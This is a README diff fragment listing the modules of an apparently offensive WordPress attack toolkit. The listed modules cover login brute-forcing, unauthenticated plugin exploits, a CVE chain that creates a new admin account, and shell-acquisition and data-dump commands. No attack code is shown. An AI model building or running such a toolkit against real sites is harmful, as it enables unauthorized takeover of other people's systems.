 │  ├─ auth.php         # brute login (xmlrpc multicall / wp-login) + wp_login
 │  ├─ mod-basic.php    # modul unauth: wp-file-manager, wp-symposium, simple-file-list, revslider
@@ -836,7 +884,7 @@ bbhx/
 │  ├─ mod-wp2shell.php # modul core unauth: WP2Shell (CVE-2026-63030 + CVE-2026-60137) REST batch desync + SQLi -> admin baru
 │  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
 │  ├─ acquire.php      # orchestrator acquire_shell()
-│  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/panel/info/ls/pull/push/sql/exploit/selftest
+│  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/panel/info/ls/pull/push/sql/dump/wpadmin/wpplugins/wpcli/upgrade/exploit/selftest
 └─ README.md           # dokumentasi ini
 ```
 
